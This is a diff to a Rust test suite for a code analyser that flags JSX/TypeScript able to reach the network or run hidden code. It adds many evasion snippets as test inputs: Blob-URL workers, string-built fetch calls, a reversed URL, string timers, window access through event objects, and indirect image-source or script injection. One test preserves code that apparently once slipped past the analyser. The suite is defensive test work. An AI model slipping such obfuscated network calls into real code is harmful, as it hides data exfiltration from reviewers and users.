@@ -1,6 +1,8 @@
 //! What a change can reach that the file could not before. Every trick here is one that a person who
 //! reads the code quickly can miss.
 
+use std::collections::BTreeSet;
+
 use nox_studio_engine::{Capability, Reach, Unclear, capabilities, package_of};
 
 const EMPTY: &str = "export default () => null;\n";
@@ -258,6 +260,296 @@ fn hidden_and_renamed_features_may_reach_the_network() {
     assert_eq!(hosts(&found), ["a.dev"], "{found:?}");
 }
 
+/// The body of a handler, which gets an event.
+fn handler(body: &str) -> Vec<Capability> {
+    jsx(&format!("<button onClick={{(e: any) => {{ {body} }}}} />"))
+}
+fn asks(found: &[Capability]) -> bool {
+    found.iter().any(|c| c.grant.is_some())
+}
+
+#[test]
+fn code_out_of_sight_needs_a_grant_and_names_the_hosts_in_it() {
+    let mut missed = Vec::new();
+    for code in [
+        "new Worker(URL.createObjectURL(new Blob([\"fetch('http://a.dev/w')\"])))",
+        "const code = \"importScripts('http://a.dev/s.js')\"; const b = new Blob([code]); new SharedWorker(URL.createObjectURL(b))",
+        "const u = URL.createObjectURL(new Blob([`new WebSocket(\"ws://a.dev\")`])); new Worker(u)",
+        "new Worker('data:text/javascript,fetch(\"//a.dev/x\")')",
+        "new Function(\"fetch('http://a.\" + \"dev/x')\")",
+        "node.innerHTML = '<img src=\"//a.dev/x\">'",
+        "node.innerHTML = '<img src=//a.dev/x>'",
+    ] {
+        let found = all(code);
+        assert!(hosts(&found).contains(&"a.dev"), "{code}: {found:?}");
+        assert!(
+            found.iter().any(|c| c.grant.as_deref() == Some("a.dev")),
+            "{code}: {found:?}"
+        );
+        assert!(!unclear(&found).is_empty(), "{code}: {found:?}");
+    }
+    for code in [
+        "new Worker(new URL('./w.ts', import.meta.url))",
+        "new Worker(url)",
+        "navigator.serviceWorker.register('/sw.js')",
+        "importScripts('./a.js')",
+        "const { createObjectURL } = URL",
+        "const U = URL; U.createObjectURL(blob)",
+        "URL['createObject' + 'URL'](blob)",
+        "URL[name](blob)",
+    ] {
+        if !asks(&all(code)) {
+            missed.push(code.to_string());
+        }
+    }
+    assert!(missed.is_empty(), "{missed:#?}");
+    let found = all("new Worker(URL.createObjectURL(new Blob([\"fetch('//a.dev')\"])))");
+    let asked: BTreeSet<_> = found.iter().filter_map(|c| c.grant.as_deref()).collect();
+    assert_eq!(asked.len(), 2, "{found:?}");
+    assert!(
+        found.iter().all(|c| c.name != "URL.createObjectURL"),
+        "{found:?}"
+    );
+    let found = all("new Worker('/w.js')");
+    assert!(unclear(&found).contains(&Unclear::Elsewhere), "{found:?}");
+}
+
+/// The code that got past this once, as it was.
+#[test]
+fn what_got_past_once_does_not_again() {
+    let address = "\"0995:tsohlacol.x//:ptth\".split(\"\").reverse().join(\"\")";
+    let image = "const im = (e.currentTarget as any).parentNode.querySelector(\"img\");";
+    for code in [
+        "new Worker(URL.createObjectURL(new Blob([\"fetch('http://x.localhost:5990/w');importScripts('http://x.localhost:5990/s.js')\"])));".to_owned(),
+        format!("const T = setTimeout as any; T(\"fet\" + \"ch('\" + {address} + \"')\", 1);"),
+        format!("const {{ view }} = e as any; view.fetch({address});"),
+        format!("const w9 = Object.values({{ a: (e.nativeEvent as any).view }})[0] as any; w9.fetch({address});"),
+        format!("{image} im.attributes.src.value = {address};"),
+        format!("{image} Object.assign(im, {{ [\"sr\" + \"c\"]: {address} }});"),
+        format!("const d = (e.target as any).getRootNode(); d.location = {address} + \"#\";"),
+    ] {
+        let source = format!("import {{ MouseEvent }} from 'react';\nexport default function Main() {{\n  const go = (e: MouseEvent) => {{\n    {code}\n  }};\n  return <button type=\"button\" onClick={{go}}>GO</button>;\n}}\n");
+        let found = capabilities(EMPTY, &source, "a.tsx");
+        assert!(asks(&found), "{code}: {found:?}");
+    }
+}
+
+#[test]
+fn a_timer_that_may_get_a_text_asks() {
+    let mut missed = Vec::new();
+    for code in [
+        "const T = setTimeout; T('fet' + 'ch(1)')",
+        "const T = setTimeout as any; T(text)",
+        "const T = window.setInterval; T(make())",
+        "setTimeout(text, 1)",
+        "setTimeout(['go', '()'].join(''), 1)",
+        "((run) => setTimeout(run))('go()')",
+        "const { setTimeout: T } = window",
+        "[setTimeout][0]('go()')",
+        "setTimeout.call(null, 'go()')",
+        "let T; T = setTimeout; T('go()')",
+        "setTimeout(...given)",
+    ] {
+        if !asks(&all(code)) {
+            missed.push(code.to_string());
+        }
+    }
+    assert!(missed.is_empty(), "{missed:#?}");
+}
+
+#[test]
+fn every_way_to_a_window_leads_to_the_network() {
+    let mut missed = Vec::new();
+    for code in [
+        "const { view } = e; view.fetch(u)",
+        "Object.values({ a: e.nativeEvent.view })[0].fetch(u)",
+        "e.view.fetch(u)",
+        "e.view[k](u)",
+        "e['vi' + 'ew'].fetch(u)",
+        "e[k].fetch(u)",
+        "e[a][b](u)",
+        "const v = e.nativeEvent?.view; v?.fetch(u)",
+        "const { nativeEvent: { view: w } } = e; w[k](u)",
+        "let w: any; ({ view: w } = e); w.fetch(u)",
+        "const { [k]: w } = e; w.fetch(u)",
+        "const { ownerDocument } = e.target; ownerDocument.defaultView.fetch(u)",
+        "e.target.ownerDocument.defaultView.fetch(u)",
+        "e.currentTarget.ownerDocument[k].fetch(u)",
+        "e.target.getRootNode().defaultView.fetch(u)",
+        "const d = e.target.getRootNode(); d.location = u",
+        "e.target.getRootNode().location.href = u",
+        "e.composedPath().at(-1).fetch(u)",
+        "e.composedPath()[8].fetch(u)",
+        "for (const x of e.composedPath()) x.fetch?.(u)",
+        "e.composedPath().forEach((x: any) => x.fetch?.(u))",
+        "Object.entries(e.nativeEvent).forEach(([, x]: any) => x[k](u))",
+        "const box: any = {}; box.a = e; box.a.b.fetch(u)",
+        "const box: any[] = []; box.push(e.nativeEvent); box[0][k](u)",
+        "Reflect.get(e, k).fetch(u)",
+        "Reflect.get(e, 'view')",
+        "Object.getOwnPropertyDescriptor(e, k)",
+        "((x: any, y: string) => x[y](u))(e, 'z')",
+        "const get = (x: any, y: string) => x[y]; get(e, 'z')",
+        "e.view.location = u",
+        "e.view.setTimeout(u)",
+        "try { throw e } catch (x: any) { x.view.fetch(u) }",
+        "(function (this: any) { this.fetch(u) }).call(e)",
+        "e.target.constructor.constructor(u)()",
+        "const C = (() => {}).constructor; C(u)()",
+        "([] as any)[a][b](u)()",
+    ] {
+        if !asks(&handler(code)) {
+            missed.push(code.to_string());
+        }
+    }
+    for code in [
+        "event.view.fetch(u)",
+        "window.addEventListener('load', (e) => e.currentTarget.fetch(u))",
+        "window.onload = ({ currentTarget }) => currentTarget[k](u)",
+        "function go({ view }) { view.fetch(u) }",
+        "function Go(e) { const { view } = e; view.fetch(u) }\nconst a = <b onClick={Go} />",
+        "function Go({ v }) { v.fetch(u) }\nconst a = <b onClick={(e) => { x = <Go v={e} /> }} />",
+        "frames[0].fetch(u)",
+        "top.fetch(u)",
+        "parent[k](u)",
+    ] {
+        if !asks(&all(code)) {
+            missed.push(code.to_string());
+        }
+    }
+    assert!(missed.is_empty(), "{missed:#?}");
+}
+
+#[test]
+fn what_may_set_an_address_on_an_element_asks() {
+    let mut missed = Vec::new();
+    for code in [
+        "im.attributes.src.value = u",
+        "im.attributes[0].value = u",
+        "im.attributes.getNamedItem('src').value = u",
+        "const { attributes } = im; attributes.src.value = u",
+        "const a = im.attributes; a.src.nodeValue = u",
+        "im.getAttributeNode('src').value = u",
+        "const a = document.createAttribute('src'); a.value = u",
+        "Object.assign(im, { ['sr' + 'c']: u })",
+        "Object.assign(im, { [k]: u })",
+        "Object.assign(im, { src: u })",
+        "Object.assign(im, more)",
+        "Object.assign(im, { innerHTML: u })",
+        "const props = { src: u }; Object.assign(im, props)",
+        "Object.assign(location, { href: u })",
+        "Object.defineProperty(im, k, { value: u })",
+        "Reflect.set(im, 'src', u)",
+        "Reflect.set(im, k, u)",
+        "im[k] = u",
+        "for (const k in more) im[k] = more[k]",
+        "Object.entries(more).forEach(([k, v]) => { im[k] = v })",
+        "im.setAttribute(k, u)",
+        "im.setAttribute('onclick', u)",
+        "im.setAttribute('style', u)",
+        "im.setAttribute.call(im, 'src', u)",
+        "const { setAttribute } = im",
+        "Object.getOwnPropertyDescriptor(HTMLImageElement.prototype, 'src').set.call(im, u)",
+        "document.evaluate('//@src', document).iterateNext().value = u",
+        "im.style.background = u",
+        "im.style.cssText = u",
+        "im.style.setProperty('background-image', u)",
+        "im.style.setProperty(k, u)",
+        "im.style.setProperty('--a', make(u))",
+        "sheet.replaceSync(u)",
+        "new FontFace('a', u)",
+        "document.createElement(tag)",
+        "e.target.ownerDocument.createElement('scr' + 'ipt').text = u",
+    ] {
+        let code = format!("const im = e.target.querySelector('img'); {code}");
+        if !asks(&handler(&code)) {
+            missed.push(code.to_string());
+        }
+    }
+    for code in [
+        "<img {...{ ['sr' + 'c']: props.u }} />",
+        "<div {...{ [props.k]: props.u }} />",
+        "<div {...{ dangerouslySetInnerHTML: props.u }} />",
+        "<div style={{ backgroundImage: props.u.split('').reverse().join('') }} />",
+        "<style>{props.u}</style>",
+        "<b ref={(im: any) => { im[props.k] = props.u; }} />",
+    ] {
+        if !asks(&jsx(code)) {
+            missed.push(code.to_string());
+        }
+    }
+    assert!(missed.is_empty(), "{missed:#?}");
+}
+
+/// The server reads this while it holds the file.
+#[test]
+fn names_that_stand_for_each_other_do_not_take_forever() {
+    let many = |name: &str, by: &str| vec![name; 40].join(by);
+    let started = std::time::Instant::now();
+    for code in [
+        format!("const a = {}; x[a](1); setTimeout(a);", many("a", " + ")),
+        format!(
+            "const a = {}; const b = {}; x[a] = b; fetch(a);",
+            many("b", " || "),
+            many("a", " || ")
+        ),
+        format!("const a = x[k] || {}; a();", many("a", " || ")),
+        "const a = a; const b = e.attributes; const c = c.attributes; a[c](b);".to_owned(),
+        format!("{} fetch(a)", "a.b = a[k]; a.push(a);".repeat(400)),
+    ] {
+        assert!(asks(&all(&code)), "{code}");
+    }
+    assert!(started.elapsed().as_secs() < 20);
+}
+
+/// A question that comes with everything is one that nobody reads.
+#[test]
+fn code_that_is_easy_to_follow_asks_nothing() {
+    for code in [
+        "const T = setTimeout; T(() => {}, 1);",
+        "const wait = () => new Promise((done) => setTimeout(done, 100));",
+        "const id = window.setTimeout(() => {}, 1); clearTimeout(id);",
+        "const names = { a: 'A' }; const f = (k: 'a') => names[k];",
+        "const actions = { a: () => 1 }; const f = (k: 'a') => actions[k]();",
+        "const rows = [{ a: 1 }]; const a = rows.map((row) => row[key]);",
+        "const rows = [{ a: 1 }]; rows.map((row, i) => use(rows[i], rows[i + 1], rows[rows.length - 1]));",
+        "const sums: any = {}; for (const r of [1, 2]) sums[r] = (sums[r] ?? 0) + 1; use(sums[key]);",
+        "const all = Object.assign({}, a, b);",
+        "const same = Object.prototype.hasOwnProperty.call({}, 'a');",
+        "for (let i = 0; i < 3; i++) use(list[i]);",
+    ] {
+        assert!(!asks(&all(code)), "{code}: {:?}", all(code));
+    }
+    for code in [
+        "setValues({ ...values, [e.target.name]: e.target.value })",
+        "setFile(e.target.files[0])",
+        "setView('list'); e.preventDefault(); e.currentTarget.focus()",
+        "e.currentTarget.style.width = `${width}px`",
+        "e.currentTarget.style.setProperty('--x', `${e.clientX}px`)",
+        "e.currentTarget.setAttribute('aria-busy', 'true')",
+    ] {
+        assert!(!asks(&handler(code)), "{code}: {:?}", handler(code));
+    }
+    for code in [
+        "<b className={styles[props.kind]}>{labels[props.kind]}</b>",
+        "<Tabs value={props.view} onChange={props.onView} />",
+        "<div {...rest} />",
+        "<div style={{ background: props.color, width: size(props.a) }} />",
+    ] {
+        let code = format!(
+            "import styles from './a.module.css'; import {{ labels, rest }} from './b'; export const A = (props: any) => {code};"
+        );
+        assert!(!asks(&all(&code)), "{code}: {:?}", all(&code));
+    }
+    let own = "import { useState } from 'react';
+export function List({ view, rows, ...rest }: any) {
+  const [sort, setSort] = useState({ key: 'a' });
+  const shown = view === 'grid' ? rows : rows.filter((row: any) => row[sort.key]);
+  return <ul {...rest} data-view={view}>{shown.map((row: any) => <li key={row.id}>{row[sort.key]}</li>)}</ul>;
+}";
+    assert!(!asks(&all(own)), "{:?}", all(own));
+}
+
 #[test]
 fn text_that_becomes_code_or_elements_can_do_anything() {
     for (code, kind) in [
@@ -373,7 +665,6 @@ fn ordinary_code_uses_nothing() {
         "const text = 'See https://a.dev for more.';",
         "const name = navigator.userAgent + location.pathname;",
         "const { pathname } = location;",
-        "a.download = URL.createObjectURL(blob); a.href = URL.createObjectURL(blob);",
         "const same = a.constructor === b.constructor;",
         "dialog.open('a', 'b');",
     ] {
@@ -402,7 +693,6 @@ fn the_server_of_the_page_needs_no_grant() {
         "fetch('/api/users')",
         "fetch(`/api/users/${id}`)",
         "fetch('./a.json')",
-        "new Worker(new URL('./w.ts', import.meta.url))",
     ] {
         let found = all(code);
         assert_eq!(found.len(), 1, "{code}: {found:?}");
